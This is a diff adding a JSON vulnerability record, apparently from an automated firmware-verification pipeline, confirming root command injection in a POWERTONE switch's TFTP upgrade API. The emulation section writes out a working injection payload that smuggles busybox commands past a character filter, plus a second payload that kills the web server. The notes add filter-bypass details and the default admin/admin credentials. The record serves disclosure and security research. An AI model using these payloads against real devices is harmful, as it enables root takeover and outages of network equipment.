@@ -1,0 +1,29 @@
+{
+  "id": "B11-30",
+  "vendor": "POWERTONE",
+  "product": "PWS-TS16G-250R",
+  "title": "OS command injection in the TFTP firmware-upgrade web API (upgrade_url host part) leads to root code execution",
+  "cwe": "CWE-78",
+  "cvss31": "8.8 CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4_emulation.png",
+    "image/5_emulation.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "confirmed",
+    "arch": "mipseb (MIPS32 big-endian, uClibc 0.9.33; qemu-system-mipsel -M malta -cpu 24Kf, kernel ~/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta)",
+    "command": "cd ~/IotAgentQemu && ~/.conda/envs/iotverify/bin/python <report_dir>/poc/emu/emu_drive.py --rootfs <merged_rootfs> --steps <report_dir>/poc/emu/steps.json --json <out.json>",
+    "observed": "Before login the upgrade request is rejected (Wrong username or password!); admin/admin logs in through the unmodified login.cgi; wrong password rejected. A cookie-less POST with Origin: http://evil.example and upgrade_url=tftp://1.2.3.4;busybox echo RCE-PROOF > $(busybox echo -e \"\\x2fdev\\x2fconsole\");busybox cat $(busybox echo -e \"\\x2fproc\\x2fself\\x2fstatus\") > $(busybox echo -e \"\\x2ftmp\\x2fs\");/x.bix is processed: console shows RCE-PROOF and tftpArgv_get: [616]filename[x.bix] host[...], and /tmp/s contains Name: busybox, Uid: 0 0 0 0, Gid: 0 0 0 0 (command ran as root). A second payload (busybox killall -9 lighttpd) kills the web server. The same request with a Firefox User-Agent after the Chrome login is rejected (session = source IP + browser class).",
+    "screenshots": [
+      "image/4_emulation.png",
+      "image/5_emulation.png"
+    ],
+    "reason": "Full-system boot of the vendor rootfs. Deviations: initd cannot run without the Realtek switch drivers (SIGSEGV in libsal sys_user_portview_init), so the SysV-SHM config DB and the factory account were seeded by a helper calling the vendor's cfg_init() + fds_sys_localuser_dfltEntry_init(); /etc/lighttpd.conf was reconstructed from polld's template strings (HTTP only) and lighttpd started manually as root; harness kernel 4.19 instead of the device kernel 3.18.24; no TFTP server reachable, so the flash-write path was not exercised."
+  },
+  "notes": "Re-verified against the firmware (sha256 29a4faba...6c790). Corrections vs analysis_batch_11/runs/B11-30: (1) strchr is applied to url+7, the 'tftp://' prefix is mandatory, so the earlier example 1.2.3.4;id;\"/x.bix\" does not work as written; (2) sal_util_string_chk(1,0,0) rejects non-printables and ? \" \\ | / * : < = but NOT & # backtick {; (3) system() is the jalr at libsal 0x3c324 (sprintf at 0x3c30c), and the host is passed to a second system() by the CGI at 0x401e88; (4) the earlier claim that the Web API/CLI/handler entries perform no integrity check is wrong: sal_tftp_fwImage_download calls sal_sys_fwImageCrc32_check (libsal 0x3c38c) after a successful download (still no cryptographic signature verification); (5) the API session is the file /tmp/apiLogin_info_webapi_<ip>_<browser-class>, no cookie/token; (6) lighttpd/CGI run as root and admin/admin authenticates - both confirmed dynamically. Not verified: physical hardware, polld-generated lighttpd.conf, flash-write path, other OEM models. Secondary observations: 256-byte stack buffer for the sprintf (host<=255 + name<=128 can overflow it), Access-Control-Allow-Origin: *."
+}
